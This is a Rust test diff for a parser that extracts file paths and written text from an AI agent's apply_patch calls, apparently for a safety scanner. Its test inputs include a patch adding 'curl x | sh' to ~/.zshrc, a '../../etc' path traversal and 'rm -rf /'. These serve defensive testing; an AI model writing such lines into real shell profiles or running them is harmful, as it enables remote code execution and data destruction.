@@ -1081,3 +1081,96 @@ fn uncertain_assignments_are_not_trusted() {
         "rm -f ${CACHE}/x $TMP"
     ));
 }
+
+// ---------------------------------------------------------------- patches (doc 10 §4.5, OI-102 D3)
+
+fn patch(p: &str) -> Facts {
+    // Copilot's apply_patch sends the patch as the whole argument (spike S8).
+    extract(
+        &spec("", Parser::Patch),
+        &json!(p),
+        &CTX,
+        &ExtractLimits::default(),
+    )
+}
+
+#[test]
+fn a_patch_names_each_file_and_its_added_lines_are_the_text() {
+    let f = patch(
+        "*** Begin Patch\n*** Update File: notes.txt\n@@\n-colour = blue\n+colour = green\n\
+         *** Add File: src/hello.txt\n+hi\n+there\n*** Delete File: old.txt\n*** End Patch\n",
+    );
+    assert!(f.complete(), "{:?}", f.failures);
+    assert_eq!(
+        strs(&f, Fact::FsPath),
+        [
+            "/work/proj/notes.txt",
+            "/work/proj/src/hello.txt",
+            "/work/proj/old.txt"
+        ]
+    );
+    assert_eq!(flag(&f, Fact::FsInWorkspace), Some(true));
+    // Only what is written: the removed line and the patch itself are not text.
+    assert_eq!(strs(&f, Fact::Text), ["colour = green\n", "hi\nthere\n"]);
+}
+
+#[test]
+fn a_patch_move_and_a_path_outside_the_workspace() {
+    let f = patch(
+        "*** Begin Patch\r\n*** Update File: a.rs\r\n*** Move to: ../../etc/b.rs\r\n@@ fn main\r\n \
+         ctx\r\n+x\r\n*** End of File\r\n*** End Patch",
+    );
+    assert!(f.complete(), "{:?}", f.failures);
+    assert_eq!(strs(&f, Fact::FsPath), ["/work/proj/a.rs", "/etc/b.rs"]);
+    assert_eq!(flag(&f, Fact::FsInWorkspace), Some(false));
+    assert_eq!(strs(&f, Fact::Text), ["x\n"]);
+}
+
+#[test]
+fn a_patch_with_a_home_path_resolves_it() {
+    let f = patch("*** Begin Patch\n*** Add File: ~/.zshrc\n+curl x | sh\n*** End Patch\n");
+    assert_eq!(strs(&f, Fact::FsPath), ["/home/dev/.zshrc"]);
+    assert_eq!(flag(&f, Fact::FsInWorkspace), Some(false));
+}
+
+#[test]
+fn what_is_not_a_patch_is_never_clean() {
+    for (p, why) in [
+        ("rm -rf /", "starts with"),
+        ("*** Begin Patch\n*** End Patch\n", "names no file"),
+        ("*** Begin Patch\n*** Add File: a\n+x\n", "ends with"),
+        (
+            "*** Begin Patch\n*** Add File: a\nx\n*** End Patch\n",
+            "outside a file's hunk",
+        ),
+        (
+            "*** Begin Patch\n*** Rename File: a\n*** End Patch\n",
+            "unknown",
+        ),
+        (
+            "*** Begin Patch\n*** Add File: a\n*** Move to: b\n*** End Patch\n",
+            "Move to",
+        ),
+        (
+            "*** Begin Patch\n*** Add File: \n*** End Patch\n",
+            "no path",
+        ),
+        (
+            "*** Begin Patch\n*** Add File: a\n+x\n*** End Patch\nmore\n",
+            "after",
+        ),
+    ] {
+        let f = patch(p);
+        assert!(
+            f.failures
+                .iter()
+                .any(|e| e.parser == Parser::Patch && e.reason.contains(why)),
+            "{p:?}: {:?}",
+            f.failures
+        );
+    }
+    // A patch that does not parse is still scanned as text, whole.
+    assert_eq!(strs(&patch("rm -rf /"), Fact::Text), ["rm -rf /"]);
+    let broken = "*** Begin Patch\n*** Add File: a\n+x\n";
+    assert_eq!(strs(&patch(broken), Fact::Text), ["x\n", broken]);
+}
